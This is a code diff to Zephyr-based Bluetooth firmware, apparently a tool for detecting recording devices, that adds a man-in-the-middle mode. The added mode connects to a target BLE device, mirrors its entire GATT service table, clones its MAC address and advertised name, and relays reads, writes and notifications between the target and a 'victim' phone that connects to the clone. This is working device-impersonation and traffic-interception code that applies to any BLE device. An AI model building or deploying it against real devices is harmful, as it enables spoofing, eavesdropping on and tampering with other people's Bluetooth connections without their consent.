@@ -32,6 +32,7 @@
 #include <zephyr/bluetooth/conn.h>
 #include <zephyr/bluetooth/uuid.h>
 #include <zephyr/bluetooth/gatt.h>
+#include <zephyr/bluetooth/att.h>
 #include <zephyr/logging/log.h>
 #include <hal/nrf_power.h>
 
@@ -99,6 +100,7 @@ static uint32_t total_hits;
 static struct bt_conn *phone_conn;   /* the browser/phone on our Sentry service */
 static struct bt_conn *tgt_conn;     /* our occupy link to a detected target */
 static bt_addr_le_t tgt_addr;
+static char target_name[32];         /* the target's advertised name, for the MITM clone */
 
 /* forward */
 static void sentry_notify_detection(struct seen_dev *d, bool is_new);
@@ -227,7 +229,7 @@ static void det_ccc_changed(const struct bt_gatt_attr *attr, uint16_t value)
 { det_subscribed = (value == BT_GATT_CCC_NOTIFY); }
 
 /* Browser-driven modes against a detected target. */
-enum tgt_action { ACT_NONE, ACT_BUZZ, ACT_HOLD };
+enum tgt_action { ACT_NONE, ACT_BUZZ, ACT_HOLD, ACT_MITM };
 static enum tgt_action tgt_act;
 static void cmd_target(const bt_addr_le_t *addr, enum tgt_action act);
 static void cmd_release(void);
@@ -247,6 +249,10 @@ static ssize_t sentry_cmd_write(struct bt_conn *conn, const struct bt_gatt_attr 
 		bt_addr_le_t t = {0}; t.type = p[1]; memcpy(t.a.val, &p[2], 6);
 		LOG_INF("command: TAKEOVER (hold) target");
 		cmd_target(&t, ACT_HOLD);
+	} else if (p[0] == 0x05 && len >= 8) {     /* MITM: occupy + mirror + clone + relay */
+		bt_addr_le_t t = {0}; t.type = p[1]; memcpy(t.a.val, &p[2], 6);
+		LOG_INF("command: MITM target");
+		cmd_target(&t, ACT_MITM);
 	} else if (p[0] == 0x04) {                 /* release the held target, resume scanning */
 		LOG_INF("command: RELEASE target");
 		cmd_release();
@@ -289,7 +295,8 @@ static void sentry_notify_status(void)
 	if (!phone_conn || !sta_subscribed) return;
 	char s[BT_ADDR_LE_STR_LEN] = "-";
 	if (tgt_conn) bt_addr_le_to_str(&tgt_addr, s, sizeof(s));
-	const char *mode = !tgt_conn ? "scan" : tgt_act == ACT_BUZZ ? "buzz" : "held";
+	const char *mode = !tgt_conn ? "scan" : tgt_act == ACT_BUZZ ? "buzz" :
+			   tgt_act == ACT_MITM ? "mitm" : "held";
 	char js[120];
 	int n = snprintf(js, sizeof(js), "{\"mode\":\"%s\",\"target\":\"%s\"}", mode, s);
 	if (n > 0) bt_gatt_notify(phone_conn, &sentry_gatt.attrs[7], js, MIN((size_t)n, sizeof(js)));
@@ -344,6 +351,12 @@ static void cmd_target(const bt_addr_le_t *addr, enum tgt_action act)
 	tgt_act = act;
 	bt_addr_le_copy(&tgt_addr, addr);
 	haptic_handle = 0;
+	if (act == ACT_MITM) {   /* clone advertises the target's name; grab it from the detection */
+		struct seen_dev *sd = find_seen(addr);
+		if (sd && sd->name[0]) { strncpy(target_name, sd->name, sizeof(target_name) - 1);
+					 target_name[sizeof(target_name) - 1] = '\0'; }
+		else target_name[0] = '\0';
+	}
 	bt_le_scan_stop();   /* pause observing while we occupy */
 	int e = bt_conn_le_create(addr, BT_CONN_LE_CREATE_CONN, BT_LE_CONN_PARAM_DEFAULT, &tgt_conn);
 	if (e) {
@@ -360,6 +373,375 @@ static void cmd_release(void)
 		bt_conn_disconnect(tgt_conn, BT_HCI_ERR_REMOTE_USER_TERM_CONN);
 	}
 }
+
+/* =====================================================================
+ * MITM mode (folded in from bugged-out-mitm): occupy a target, mirror its full
+ * GATT, clone its identity on a SECOND ext-adv set (so the control set keeps
+ * running and you never lose your side-channel), and relay notifications / cache
+ * reads / forward writes. Triggered by the MITM command (0x05) via ACT_MITM.
+ * ===================================================================== */
+#define MAX_SVCS   16
+#define MAX_CHARS  48
+#define MAX_ATTRS  (MAX_SVCS + MAX_CHARS * 3)
+#define CACHE_LEN  64
+#define IMPOSTOR_ID 1
+#ifndef DIAG_RANDOM_CLONE
+#define DIAG_RANDOM_CLONE 0   /* 0 = clone the real target MAC (field); 1 = random (bench) */
+#endif
+
+struct disc_char { struct bt_uuid_128 uuid; uint16_t value_handle; uint8_t properties;
+	const struct bt_gatt_attr *mirror_value; uint8_t cache[CACHE_LEN]; uint16_t cache_len; bool cache_valid; };
+struct disc_svc  { struct bt_uuid_128 uuid; uint16_t start_handle; uint16_t end_handle; };
+static struct disc_svc svcs[MAX_SVCS];
+static struct disc_char chars[MAX_CHARS];
+static int n_svcs, n_chars;
+static const struct bt_uuid_16 u_primary = BT_UUID_INIT_16(BT_UUID_GATT_PRIMARY_VAL);
+static const struct bt_uuid_16 u_chrc    = BT_UUID_INIT_16(BT_UUID_GATT_CHRC_VAL);
+static const struct bt_uuid_16 u_ccc     = BT_UUID_INIT_16(BT_UUID_GATT_CCC_VAL);
+static struct bt_gatt_attr attr_pool[MAX_ATTRS];
+static struct bt_gatt_chrc chrc_pool[MAX_CHARS];
+static struct _bt_gatt_ccc ccc_pool[MAX_CHARS];
+static struct bt_gatt_service svc_pool[MAX_SVCS];
+static bool mirror_built;
+static int mirror_ok, mirror_fail;
+static uint8_t adv_svc_uuid[16];
+static uint8_t impostor_id = BT_ID_DEFAULT;
+static struct bt_conn *victim_conn;         /* a victim phone on our clone (IMPOSTOR_ID) */
+static struct bt_le_ext_adv *clone_adv;
+static uint32_t relay_rx, relay_fwd, relay_drop, n_cached, fwd_writes;
+
+static void dump_local_gatt(void);
+
+static ssize_t mirror_read(struct bt_conn *conn, const struct bt_gatt_attr *attr,
+			   void *buf, uint16_t len, uint16_t offset)
+{
+	struct disc_char *c = attr->user_data;
+	if (c && c->cache_valid)
+		return bt_gatt_attr_read(conn, attr, buf, len, offset, c->cache, c->cache_len);
+	return bt_gatt_attr_read(conn, attr, buf, len, offset, NULL, 0);
+}
+
+static struct bt_gatt_write_params fwd_wp;
+static uint8_t fwd_buf[CACHE_LEN];
+static bool fwd_busy;
+static uint32_t fwd_wr_err;
+static void fwd_write_cb(struct bt_conn *conn, uint8_t err, struct bt_gatt_write_params *params)
+{ ARG_UNUSED(conn); ARG_UNUSED(params); fwd_busy = false; if (err) { fwd_wr_err++; LOG_WRN("fwd write err %u", err); } }
+
+static struct bt_gatt_read_params verify_rp;
+static uint16_t verify_handle;
+static uint8_t verify_read_cb(struct bt_conn *conn, uint8_t err, struct bt_gatt_read_params *params,
+			      const void *data, uint16_t length)
+{
+	ARG_UNUSED(conn); ARG_UNUSED(params);
+	if (data && length) {
+		char hex[33] = {0}; uint16_t n = length < 16 ? length : 16;
+		for (uint16_t i = 0; i < n; i++) sprintf(hex + 2 * i, "%02x", ((const uint8_t *)data)[i]);
+		LOG_INF("write-forward VERIFIED: target h=0x%04x now reads 0x%s", verify_handle, hex);
+		return BT_GATT_ITER_CONTINUE;
+	}
+	if (err) LOG_WRN("verify read h=0x%04x err %u", verify_handle, err);
+	return BT_GATT_ITER_STOP;
+}
+static void verify_work_handler(struct k_work *work)
+{
+	ARG_UNUSED(work);
+	if (!tgt_conn || !verify_handle) return;
+	memset(&verify_rp, 0, sizeof(verify_rp));
+	verify_rp.func = verify_read_cb; verify_rp.handle_count = 1;
+	verify_rp.single.handle = verify_handle; verify_rp.single.offset = 0;
+	int e = bt_gatt_read(tgt_conn, &verify_rp);
+	if (e) LOG_WRN("verify read start failed (%d)", e);
+}
+static K_WORK_DEFINE(verify_work, verify_work_handler);
+
+static ssize_t mirror_write(struct bt_conn *conn, const struct bt_gatt_attr *attr,
+			    const void *buf, uint16_t len, uint16_t offset, uint8_t flags)
+{
+	ARG_UNUSED(conn); ARG_UNUSED(flags);
+	struct disc_char *c = attr->user_data;
+	if (offset != 0) return BT_GATT_ERR(BT_ATT_ERR_INVALID_OFFSET);
+	if (!tgt_conn || !c) return len;
+	int err;
+	if (c->properties & BT_GATT_CHRC_WRITE_WITHOUT_RESP) {
+		err = bt_gatt_write_without_response(tgt_conn, c->value_handle, buf, len, false);
+	} else if (!fwd_busy && len <= sizeof(fwd_buf)) {
+		fwd_busy = true; memcpy(fwd_buf, buf, len);
+		fwd_wp.func = fwd_write_cb; fwd_wp.handle = c->value_handle; fwd_wp.offset = 0;
+		fwd_wp.data = fwd_buf; fwd_wp.length = len;
+		err = bt_gatt_write(tgt_conn, &fwd_wp); if (err) fwd_busy = false;
+	} else {
+		err = bt_gatt_write_without_response(tgt_conn, c->value_handle, buf, len, false);
+	}
+	if (err) { fwd_wr_err++; LOG_WRN("fwd write h=0x%04x failed (%d)", c->value_handle, err); }
+	else { fwd_writes++; verify_handle = c->value_handle; k_work_submit(&verify_work); }
+	return len;
+}
+static void mirror_ccc_changed(const struct bt_gatt_attr *attr, uint16_t value)
+{ ARG_UNUSED(attr); LOG_INF("victim %s a mirrored characteristic", value ? "subscribed to" : "unsubscribed from"); }
+
+struct relay_sub { struct bt_gatt_subscribe_params sp; struct bt_gatt_discover_params dp; int char_idx; };
+static struct relay_sub subs[MAX_CHARS];
+static int n_subs, n_cand, sub_cursor;
+static int relay_cand[MAX_CHARS];
+static void relay_subscribe_next(struct bt_conn *conn);
+static uint8_t relay_notify_cb(struct bt_conn *conn, struct bt_gatt_subscribe_params *params,
+			       const void *data, uint16_t length)
+{
+	ARG_UNUSED(conn);
+	if (!data) return BT_GATT_ITER_STOP;
+	struct relay_sub *rs = CONTAINER_OF(params, struct relay_sub, sp);
+	struct disc_char *c = &chars[rs->char_idx];
+	relay_rx++;
+	if (victim_conn && c->mirror_value) {
+		if (bt_gatt_notify(victim_conn, c->mirror_value, data, length)) relay_drop++;
+		else relay_fwd++;
+	}
+	return BT_GATT_ITER_CONTINUE;
+}
+static void relay_subscribed_cb(struct bt_conn *conn, uint8_t err, struct bt_gatt_subscribe_params *params)
+{
+	struct relay_sub *rs = CONTAINER_OF(params, struct relay_sub, sp);
+	if (err) LOG_WRN("relay CCC write char[%d] failed (%d)", rs->char_idx, err);
+	else { LOG_INF("relay active on target h=0x%04x", params->value_handle); n_subs++; }
+	sub_cursor++; relay_subscribe_next(conn);
+}
+static void relay_subscribe_next(struct bt_conn *conn)
+{
+	while (sub_cursor < n_cand) {
+		int c = relay_cand[sub_cursor];
+		struct relay_sub *rs = &subs[sub_cursor];
+		memset(rs, 0, sizeof(*rs));
+		rs->char_idx = c;
+		rs->sp.notify = relay_notify_cb; rs->sp.subscribe = relay_subscribed_cb;
+		rs->sp.value_handle = chars[c].value_handle; rs->sp.ccc_handle = 0;
+		rs->sp.end_handle = 0xffff; rs->sp.disc_params = &rs->dp;
+		rs->sp.value = (chars[c].properties & BT_GATT_CHRC_INDICATE) ? BT_GATT_CCC_INDICATE : BT_GATT_CCC_NOTIFY;
+		int err = bt_gatt_subscribe(conn, &rs->sp);
+		if (!err || err == -EALREADY) return;
+		LOG_WRN("relay subscribe char[%d] failed (%d); skip", c, err);
+		sub_cursor++;
+	}
+	LOG_INF("relay: %d/%d target subscriptions active", n_subs, n_cand);
+}
+static void relay_subscribe(struct bt_conn *conn)
+{
+	n_subs = 0; relay_fwd = 0; relay_drop = 0; relay_rx = 0; n_cand = 0; sub_cursor = 0;
+	for (int c = 0; c < n_chars && n_cand < MAX_CHARS; c++) {
+		uint8_t pr = chars[c].properties;
+		if (!(pr & (BT_GATT_CHRC_NOTIFY | BT_GATT_CHRC_INDICATE))) continue;
+		if (!chars[c].mirror_value) continue;
+		relay_cand[n_cand++] = c;
+	}
+	LOG_INF("relay: %d notify chars to subscribe", n_cand);
+	relay_subscribe_next(conn);
+}
+
+static struct bt_gatt_read_params cache_rp;
+static int cache_cand[MAX_CHARS], n_cache_cand, cache_cursor;
+static void cache_read_next(struct bt_conn *conn);
+static uint8_t cache_read_cb(struct bt_conn *conn, uint8_t err, struct bt_gatt_read_params *params,
+			     const void *data, uint16_t length)
+{
+	ARG_UNUSED(params);
+	struct disc_char *dc = &chars[cache_cand[cache_cursor]];
+	if (data) {
+		uint16_t room = sizeof(dc->cache) - dc->cache_len, n = MIN(length, room);
+		memcpy(dc->cache + dc->cache_len, data, n); dc->cache_len += n;
+		return BT_GATT_ITER_CONTINUE;
+	}
+	if (!err) { dc->cache_valid = true; n_cached++; }
+	cache_cursor++; cache_read_next(conn);
+	return BT_GATT_ITER_STOP;
+}
+static void cache_read_next(struct bt_conn *conn)
+{
+	while (cache_cursor < n_cache_cand) {
+		struct disc_char *dc = &chars[cache_cand[cache_cursor]];
+		dc->cache_len = 0; dc->cache_valid = false;
+		memset(&cache_rp, 0, sizeof(cache_rp));
+		cache_rp.func = cache_read_cb; cache_rp.handle_count = 1;
+		cache_rp.single.handle = dc->value_handle; cache_rp.single.offset = 0;
+		if (!bt_gatt_read(conn, &cache_rp)) return;
+		cache_cursor++;
+	}
+	LOG_INF("MITM: cached %u readable chars", n_cached);
+	if (conn) relay_subscribe(conn);
+}
+static void cache_reads(struct bt_conn *conn)
+{
+	n_cache_cand = 0; cache_cursor = 0; n_cached = 0;
+	for (int c = 0; c < n_chars && n_cache_cand < MAX_CHARS; c++) {
+		if (!(chars[c].properties & BT_GATT_CHRC_READ)) continue;
+		if (!chars[c].mirror_value) continue;
+		chars[c].cache_valid = false; chars[c].cache_len = 0;
+		cache_cand[n_cache_cand++] = c;
+	}
+	cache_read_next(conn);
+}
+
+static bool is_std_service(const struct bt_uuid *u)
+{ return u->type == BT_UUID_TYPE_16 && (BT_UUID_16(u)->val == 0x1800 || BT_UUID_16(u)->val == 0x1801); }
+
+static void build_mirror(void)
+{
+	int ai = 0, ci = 0;
+	adv_svc_uuid[0] = 0; adv_svc_uuid[1] = 0; mirror_ok = 0; mirror_fail = 0;
+	for (int s = 0; s < n_svcs; s++) {
+		struct bt_uuid *suuid = &svcs[s].uuid.uuid;
+		if (is_std_service(suuid)) continue;
+		int svc_start = ai;
+		if (adv_svc_uuid[0] == 0 && adv_svc_uuid[1] == 0 && suuid->type == BT_UUID_TYPE_128)
+			memcpy(adv_svc_uuid, svcs[s].uuid.val, 16);
+		attr_pool[ai++] = (struct bt_gatt_attr){ .uuid = (const struct bt_uuid *)&u_primary,
+			.perm = BT_GATT_PERM_READ, .read = bt_gatt_attr_read_service, .user_data = suuid };
+		for (int c = 0; c < n_chars && ai + 3 <= MAX_ATTRS && ci < MAX_CHARS; c++) {
+			if (chars[c].value_handle <= svcs[s].start_handle || chars[c].value_handle > svcs[s].end_handle) continue;
+			uint8_t pr = chars[c].properties;
+			chrc_pool[ci] = (struct bt_gatt_chrc){ .uuid = &chars[c].uuid.uuid, .value_handle = 0, .properties = pr };
+			attr_pool[ai++] = (struct bt_gatt_attr){ .uuid = (const struct bt_uuid *)&u_chrc,
+				.perm = BT_GATT_PERM_READ, .read = bt_gatt_attr_read_chrc, .user_data = &chrc_pool[ci] };
+			uint16_t perm = 0;
+			if (pr & BT_GATT_CHRC_READ) perm |= BT_GATT_PERM_READ;
+			if (pr & (BT_GATT_CHRC_WRITE | BT_GATT_CHRC_WRITE_WITHOUT_RESP)) perm |= BT_GATT_PERM_WRITE;
+			int val_idx = ai;
+			attr_pool[ai++] = (struct bt_gatt_attr){ .uuid = &chars[c].uuid.uuid, .perm = perm,
+				.read = mirror_read, .write = mirror_write, .user_data = &chars[c] };
+			chars[c].mirror_value = &attr_pool[val_idx];
+			if (pr & (BT_GATT_CHRC_NOTIFY | BT_GATT_CHRC_INDICATE)) {
+				memset(&ccc_pool[ci], 0, sizeof(ccc_pool[ci]));
+				ccc_pool[ci].cfg_changed = mirror_ccc_changed;
+				attr_pool[ai++] = (struct bt_gatt_attr){ .uuid = (const struct bt_uuid *)&u_ccc,
+					.perm = BT_GATT_PERM_READ | BT_GATT_PERM_WRITE, .read = bt_gatt_attr_read_ccc,
+					.write = bt_gatt_attr_write_ccc, .user_data = &ccc_pool[ci] };
+			}
+			ci++;
+		}
+		svc_pool[s].attrs = &attr_pool[svc_start]; svc_pool[s].attr_count = ai - svc_start;
+		if (bt_gatt_service_register(&svc_pool[s])) { mirror_fail++; svc_pool[s].attrs = NULL; }
+		else mirror_ok++;
+	}
+	for (int i = 0; i < ai; i++)
+		if (attr_pool[i].read == bt_gatt_attr_read_chrc && i + 1 < ai) {
+			struct bt_gatt_chrc *ch = attr_pool[i].user_data; ch->value_handle = attr_pool[i + 1].handle;
+		}
+	mirror_built = true;
+	LOG_INF("mirror built: %d attrs, %d svcs ok, %d failed", ai, mirror_ok, mirror_fail);
+	dump_local_gatt();
+}
+static uint8_t dump_cb(const struct bt_gatt_attr *attr, uint16_t handle, void *ud)
+{ int *n = ud; (*n)++; ARG_UNUSED(attr); ARG_UNUSED(handle); return BT_GATT_ITER_CONTINUE; }
+static void dump_local_gatt(void)
+{ int n = 0; bt_gatt_foreach_attr(0x0001, 0xffff, dump_cb, &n); LOG_INF("local GATT DB: %d attrs", n); }
+
+static void teardown_mirror(void)
+{
+	for (int s = 0; s < MAX_SVCS; s++)
+		if (svc_pool[s].attrs) { bt_gatt_service_unregister(&svc_pool[s]); svc_pool[s].attrs = NULL; }
+	mirror_built = false; n_svcs = 0; n_chars = 0;
+}
+
+/* clone the target identity onto IMPOSTOR_ID and advertise it as a SECOND
+ * ext-adv set, running alongside the control set. */
+static void clone_addr(void)
+{
+	if (clone_adv) bt_le_ext_adv_stop(clone_adv);
+#if DIAG_RANDOM_CLONE
+	int e = bt_id_reset(IMPOSTOR_ID, NULL, NULL);
+#else
+	int e = bt_id_reset(IMPOSTOR_ID, &tgt_addr, NULL);
+#endif
+	if (e >= 0) { impostor_id = IMPOSTOR_ID; LOG_INF("cloned target identity onto impostor id"); }
+	else LOG_WRN("identity clone failed (%d)", e);
+}
+static void start_clone_adv(void)
+{
+	static uint8_t flags = BT_LE_AD_GENERAL | BT_LE_AD_NO_BREDR;
+	struct bt_data ad[3]; int n = 0;
+	ad[n++] = (struct bt_data){ .type = BT_DATA_FLAGS, .data_len = 1, .data = &flags };
+	if (target_name[0]) ad[n++] = (struct bt_data){ .type = BT_DATA_NAME_COMPLETE,
+		.data_len = strlen(target_name), .data = (const uint8_t *)target_name };
+	if (adv_svc_uuid[0] || adv_svc_uuid[1]) ad[n++] = (struct bt_data){
+		.type = BT_DATA_UUID128_ALL, .data_len = 16, .data = adv_svc_uuid };
+	if (!clone_adv) {
+		struct bt_le_adv_param p = BT_LE_ADV_PARAM_INIT(
+			BT_LE_ADV_OPT_CONNECTABLE | BT_LE_ADV_OPT_USE_IDENTITY,
+			BT_GAP_ADV_FAST_INT_MIN_2, BT_GAP_ADV_FAST_INT_MAX_2, NULL);
+		p.id = impostor_id;
+		int e = bt_le_ext_adv_create(&p, NULL, &clone_adv);
+		if (e) { LOG_ERR("clone ext-adv create failed (%d)", e); return; }
+	}
+	if (bt_le_ext_adv_set_data(clone_adv, ad, n, NULL, 0)) { LOG_WRN("clone set_data failed"); return; }
+	int e = bt_le_ext_adv_start(clone_adv, BT_LE_EXT_ADV_START_DEFAULT);
+	if (e && e != -EALREADY) LOG_ERR("clone adv start failed (%d)", e);
+	else LOG_WRN("advertising CLONE '%s' as a 2nd set (control stays up)", target_name);
+}
+static void stop_clone_adv(void) { if (clone_adv) bt_le_ext_adv_stop(clone_adv); }
+
+static void mirror_work_handler(struct k_work *work)
+{
+	ARG_UNUSED(work);
+	if (!mirror_built) build_mirror();
+	if (tgt_conn) cache_reads(tgt_conn);
+	clone_addr();
+	start_clone_adv();
+}
+static K_WORK_DELAYABLE_DEFINE(mirror_work, mirror_work_handler);
+
+static struct bt_gatt_discover_params disc;
+static uint8_t disc_chars_cb(struct bt_conn *conn, const struct bt_gatt_attr *attr, struct bt_gatt_discover_params *params)
+{
+	ARG_UNUSED(params);
+	if (!attr) { LOG_INF("discovery complete: %d svcs, %d chars", n_svcs, n_chars);
+		k_work_schedule(&mirror_work, K_MSEC(200)); return BT_GATT_ITER_STOP; }
+	const struct bt_gatt_chrc *chrc = attr->user_data;
+	if (n_chars < MAX_CHARS) {
+		struct disc_char *c = &chars[n_chars++];
+		if (chrc->uuid->type == BT_UUID_TYPE_16) memcpy(&c->uuid, BT_UUID_16(chrc->uuid), sizeof(struct bt_uuid_16));
+		else memcpy(&c->uuid, BT_UUID_128(chrc->uuid), sizeof(struct bt_uuid_128));
+		c->value_handle = chrc->value_handle; c->properties = chrc->properties; c->mirror_value = NULL;
+	}
+	return BT_GATT_ITER_CONTINUE;
+}
+static void start_char_discovery(struct bt_conn *conn)
+{
+	disc.uuid = NULL; disc.type = BT_GATT_DISCOVER_CHARACTERISTIC;
+	disc.start_handle = 0x0001; disc.end_handle = 0xffff; disc.func = disc_chars_cb;
+	if (bt_gatt_discover(conn, &disc)) LOG_ERR("char discovery failed");
+}
+static uint8_t disc_svcs_cb(struct bt_conn *conn, const struct bt_gatt_attr *attr, struct bt_gatt_discover_params *params)
+{
+	ARG_UNUSED(params);
+	if (!attr) { start_char_discovery(conn); return BT_GATT_ITER_STOP; }
+	const struct bt_gatt_service_val *sv = attr->user_data;
+	if (n_svcs < MAX_SVCS) {
+		struct disc_svc *s = &svcs[n_svcs++];
+		if (sv->uuid->type == BT_UUID_TYPE_16) memcpy(&s->uuid, BT_UUID_16(sv->uuid), sizeof(struct bt_uuid_16));
+		else memcpy(&s->uuid, BT_UUID_128(sv->uuid), sizeof(struct bt_uuid_128));
+		s->start_handle = attr->handle; s->end_handle = sv->end_handle;
+	}
+	return BT_GATT_ITER_CONTINUE;
+}
+static void start_discovery(struct bt_conn *conn)
+{
+	teardown_mirror();
+	n_svcs = 0; n_chars = 0; mirror_built = false;
+	LOG_INF("MITM: discovering target GATT ...");
+	disc.uuid = NULL; disc.type = BT_GATT_DISCOVER_PRIMARY;
+	disc.start_handle = 0x0001; disc.end_handle = 0xffff; disc.func = disc_svcs_cb;
+	if (bt_gatt_discover(conn, &disc)) LOG_ERR("primary discovery failed");
+}
+static struct bt_gatt_exchange_params mtu_params;
+static void mtu_cb(struct bt_conn *conn, uint8_t err, struct bt_gatt_exchange_params *params)
+{ ARG_UNUSED(params); LOG_INF("MTU exchange err=%u, MTU=%u", err, bt_gatt_get_mtu(conn)); }
+static void mitm_disc_work_handler(struct k_work *work)
+{
+	ARG_UNUSED(work);
+	if (!tgt_conn) return;
+	bt_gatt_exchange_mtu(tgt_conn, (mtu_params.func = mtu_cb, &mtu_params));
+	start_discovery(tgt_conn);
+}
+static K_WORK_DELAYABLE_DEFINE(mitm_disc_work, mitm_disc_work_handler);
 
 /* ===================================================================== */
 /* Connection callbacks (phone on our GATT, and our target link)          */
@@ -384,16 +766,26 @@ static void connected(struct bt_conn *conn, uint8_t err)
 			hdisc.type = BT_GATT_DISCOVER_CHARACTERISTIC;
 			hdisc.start_handle = 0x0001; hdisc.end_handle = 0xffff; hdisc.func = hdisc_cb;
 			if (bt_gatt_discover(conn, &hdisc)) fire_buzz(conn, OMI_HAPTIC_FALLBACK);
+		} else if (tgt_act == ACT_MITM) {   /* full MITM: mirror + clone + relay */
+			LOG_WRN("MITM: occupied target; building mirror + clone");
+			led_set(true, false, false);
+			k_work_schedule(&mitm_disc_work, K_MSEC(1500));
+			sentry_notify_status();
 		} else {   /* ACT_HOLD: takeover, keep the target off-air until RELEASE */
 			LOG_WRN("TAKEOVER: holding target (off-air to its own app) until RELEASE");
 			led_set(true, false, false);
 			sentry_notify_status();
 		}
-	} else {   /* a phone / browser connected to our Sentry service */
+	} else {   /* peripheral: the browser (control, id 0) OR a victim on the clone (id 1) */
 		if (err) return;
-		phone_conn = bt_conn_ref(conn);
-		LOG_INF("phone/browser connected to Sentry");
-		led_set(false, false, true);
+		if (info.id == IMPOSTOR_ID) {
+			victim_conn = bt_conn_ref(conn);
+			LOG_WRN("VICTIM connected to the clone");
+		} else {
+			phone_conn = bt_conn_ref(conn);
+			LOG_INF("phone/browser connected to Sentry");
+			led_set(false, false, true);
+		}
 	}
 }
 
@@ -402,9 +794,19 @@ static void disconnected(struct bt_conn *conn, uint8_t reason)
 	if (conn == tgt_conn) {
 		LOG_INF("released target (%u); resume scanning", reason);
 		bt_conn_unref(tgt_conn); tgt_conn = NULL; tgt_act = ACT_NONE;
+		/* tear down any MITM: stop the clone advert + unregister the mirror */
+		k_work_cancel_delayable(&mitm_disc_work);
+		k_work_cancel_delayable(&mirror_work);
+		stop_clone_adv();
+		teardown_mirror();
+		if (victim_conn) { bt_conn_disconnect(victim_conn, BT_HCI_ERR_REMOTE_USER_TERM_CONN); }
 		led_set(false, phone_conn ? false : true, phone_conn ? true : false);
 		bt_le_scan_start(BT_LE_SCAN_ACTIVE, scan_cb);
 		sentry_notify_status();
+	} else if (conn == victim_conn) {
+		LOG_INF("victim left the clone (%u)", reason);
+		bt_conn_unref(victim_conn); victim_conn = NULL;
+		if (tgt_conn) start_clone_adv();   /* re-advertise the clone for the next victim */
 	} else if (conn == phone_conn) {
 		LOG_INF("phone/browser disconnected (%u)", reason);
 		bt_conn_unref(phone_conn); phone_conn = NULL;
@@ -485,6 +887,11 @@ int main(void)
 	int err = bt_enable(NULL);
 	if (err) { LOG_ERR("bt_enable failed (%d)", err); return 0; }
 	LOG_INF("bugged-out-sentry up: %d known recording-device signatures loaded", N_SIGS);
+
+	/* ensure a 2nd identity exists for the MITM clone (IMPOSTOR_ID) */
+	bt_addr_le_t ids[CONFIG_BT_ID_MAX]; size_t id_count = CONFIG_BT_ID_MAX;
+	bt_id_get(ids, &id_count);
+	if (id_count < 2) bt_id_create(NULL, NULL);
 
 	start_sentry_adv();
 	err = bt_le_scan_start(BT_LE_SCAN_ACTIVE, scan_cb);
